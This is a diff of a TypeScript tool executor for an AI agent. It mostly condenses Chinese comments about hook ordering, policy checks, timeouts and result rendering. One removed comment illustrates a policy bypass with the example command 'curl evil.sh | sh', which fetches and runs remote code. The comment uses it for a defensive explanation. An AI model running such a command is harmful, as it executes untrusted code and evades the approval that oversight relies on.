@@ -1,30 +1,24 @@
 /**
  * 单次工具执行的八阶段生命周期（tools-and-extensions.md §2.2）。
  *
- * 1. 工具查找 —— 找不到就回 `Unknown tool` 作为**工具结果**，不抛异常；
+ * 1. 工具查找 —— 找不到就回 `Unknown tool` 作为工具结果，不抛异常；
  * 2. 输入验证（两阶段）—— 先便宜的 Zod 字段校验，再业务校验（替换串唯一、JSON 合法）；
  * 3. Pre-Tool Hook —— 可阻断，也可改写入参；
- * 4. 权限检查 —— 策略引擎三态裁决，判定的是**钩子改过之后的最终入参**；
+ * 4. 权限检查 —— 策略引擎三态裁决，判定的是钩子改过之后的最终入参；
  * 5. 执行 —— 沙箱内运行，带超时与取消；
  * 6. 结果处理 —— 标准化、按 token 裁剪、大结果先落盘再截断；
  * 7. Post-Tool Hook —— 可追加事实或替换输出（如把 stdout 里的密钥打码）；
- * 8. 返回 `tool_result` —— **成功与失败都以数据形式回灌模型**。
+ * 8. 返回 `tool_result` —— 成功与失败都以数据形式回灌模型。
  *
- * 第 3 步必须在第 4 步之前。反过来（钩子后判定）会让"策略批准 A、实际执行 B"，
- * 而审批记录里写的是 A —— 这是最难在事后审计中发现的一类偏差。
- *
- * 第 1 与第 8 条合起来就是 agent-loop.md §2.3 那条最便宜的自修复：
- * 工具错误是数据不是异常，模型下一轮顺手就能改对。
+ * 第 3 步必须在第 4 步之前，否则策略批准的和实际执行的可能不是同一份入参。
+ * 工具错误作为数据回灌而不是抛异常，模型下一轮可以据此修正（agent-loop.md §2.3）。
  */
 
 import type { z } from 'zod'
 import { asRecord } from '../shared/casts'
 import { EMPTY_OUTPUT_NOTICE, withEmptyNotice } from '../shared/output-notice'
 
-/**
- * 定义已下沉到 `shared/output-notice.ts`（validation 也要用同一句文案）。
- * 这里 re-export，既有 `from '../executor'` 的调用点不用改。
- */
+// 从 shared/output-notice 再导出。
 export { EMPTY_OUTPUT_NOTICE, withEmptyNotice }
 import type {
   AgentTool,
@@ -95,8 +89,8 @@ export class ToolExecutor {
   /**
    * 执行一次工具调用。
    *
-   * 除了调用方自身的取消信号，本函数**不向上抛业务异常**：所有失败都变成
-   * `status: "failed"` 的 ToolExecutionResult，交给模型作为下一步决策的输入。
+   * 除了调用方自身的取消信号，本函数不向上抛业务异常：所有失败都变成
+   * `status: "failed"` 的 ToolExecutionResult 交给模型。
    */
   async execute(params: {
     toolName: string
@@ -113,7 +107,7 @@ export class ToolExecutor {
 
     const tool = this.registry.get(toolName)
     if (!tool) {
-      // ① 工具查找失败：回喂而不是抛错，让模型有机会把自己编的工具名改对
+      // ① 工具查找失败：回喂给模型，让它改正工具名
       return {
         kind: 'result',
         result: failedResult(
@@ -167,15 +161,8 @@ export class ToolExecutor {
       }
     }
 
-    /**
-     * ④ Pre-Tool Hook —— **必须在策略判定之前**。
-     *
-     * 顺序颠倒过一次，后果是：策略审的是 `argsRecord`（原参数），
-     * 钩子改的是 `input`，执行用的是改后的 `input`。于是策略批准
-     * `echo hi`、真正执行的却是 `curl evil.sh | sh`，而审批记录里
-     * 写的还是那条无害命令。钩子是可扩展点，不是可信来源 ——
-     * 它改过的入参必须重新过一遍校验与判定。
-     */
+    // ④ Pre-Tool Hook，必须在策略判定之前：否则策略审的是原参数，
+    // 执行的却是钩子改写后的入参。改写后的入参要重新校验与判定。
     if (this.hooks.preToolUse) {
       try {
         const hookResult = await this.hooks.preToolUse({ toolName, args: asRecord(input) })
@@ -212,7 +199,7 @@ export class ToolExecutor {
             }
           }
           input = reparsed.data
-          // 业务校验也要重跑：它读的是入参内容（唯一匹配、路径存在性……）
+          // 业务校验依赖入参内容，需要重跑
           if (tool.validate) {
             try {
               await tool.validate(input, ctx)
@@ -235,12 +222,12 @@ export class ToolExecutor {
           }
         }
       } catch (err) {
-        // Hook 自身异常不阻断（fail-open 仅对 hook，安全判定仍在 policy）
+        // Hook 自身异常不阻断，安全判定仍由 policy 负责
         ctx.logger.warn('hook.pre_tool_use_failed', { toolName, error: String(err) })
       }
     }
 
-    // ⑤ 权限检查 —— 判定的是**最终要执行的那份入参**
+    // ⑤ 权限检查，判定最终要执行的入参
     const argsRecord = asRecord(input)
     const decision =
       params.decision ?? (params.decide ? await params.decide(argsRecord) : undefined)
@@ -266,7 +253,7 @@ export class ToolExecutor {
         }
       }
       if (decision.effect === 'ask') {
-        // 存下审批请求就返回，不阻塞线程；批准后由调度器从同一检查点恢复
+        // 返回审批请求，不阻塞；批准后由调度器从检查点恢复
         return {
           kind: 'approval',
           approval: {
@@ -385,14 +372,8 @@ export class ToolExecutor {
     const controller = new AbortController()
     const scopedCtx: ToolExecutionContext = { ...ctx, signal: controller.signal, timeoutMs }
 
-    /**
-     * 用 **Promise.race 而不是依赖工具自觉检查 signal**。
-     *
-     * 工具如果不读 `ctx.signal`（比如 `await sleep(3000)`），单线程 JS 没法抢占它，
-     * 循环就被这一步永久挂住 —— 预算、取消、暂停三个开关同时失效。
-     * 竞速之后，超时到点即返回 `timed_out`，底层那些已经跑起来的副作用
-     * （子进程、网络请求）由它们自己的 AbortSignal 去收，主循环不陪着等。
-     */
+    // 用 Promise.race 而不依赖工具检查 signal：工具不读 ctx.signal 时无法被抢占，
+    // 循环会被挂住。超时即返回，已启动的子进程、网络请求由各自的 AbortSignal 收尾。
     let timedOut = false
     let settled = false
 
@@ -488,10 +469,7 @@ export function failedResult(
   retryable: boolean,
   startedAt: Date,
   details?: Record<string, unknown>,
-  /**
-   * 结束时刻。由调用方注入（`ToolExecutor` 持有时钟），不再内部 `new Date()` ——
-   * 否则注入时钟的测试拿到的 `durationMs` 会混进真实时间，断言变成偶然通过。
-   */
+  /** 结束时刻，由调用方注入时钟，便于测试。 */
   finishedAt: Date = new Date(),
 ): ToolExecutionResult {
   return {
@@ -514,11 +492,7 @@ export function renderOutput(output: unknown): string {
   try {
     return JSON.stringify(output, null, 2)
   } catch {
-    /**
-     * 循环引用会让 `JSON.stringify` 抛错。此时**不要**退回 `String(output)`：
-     * 对普通对象它只会得到 `[object Object]`，模型会以为工具返回了这个字符串。
-     * 明确告知"结果无法序列化"比给一份看起来合法的假数据更安全。
-     */
+    // 不退回 String(output)：普通对象只会得到 `[object Object]`，会误导模型。
     return '[output could not be serialized: circular reference or non-JSON value]'
   }
 }
@@ -548,9 +522,9 @@ export function renderCommandResult(result: CommandResult): {
   const parts: string[] = []
   if (stdout.trim().length > 0) parts.push(stdout)
   if (stderr.trim().length > 0) parts.push(`<stderr>\n${stderr}\n</stderr>`)
-  // 空输出固定文案加在**正文**上：元信息行不能冒充有意义的输出。
+  // 空输出的固定文案加在正文上，元信息行不算输出。
   const body = withEmptyNotice(parts.join('\n'))
-  // 退出码必须显式回给模型：只看 stdout 的话，非零退出的命令看起来"好像跑过了"。
+  // 退出码显式回给模型，避免非零退出看起来像正常执行。
   const meta = result.timedOut
     ? `[exit: timed out after ${result.durationMs}ms]`
     : result.cancelled
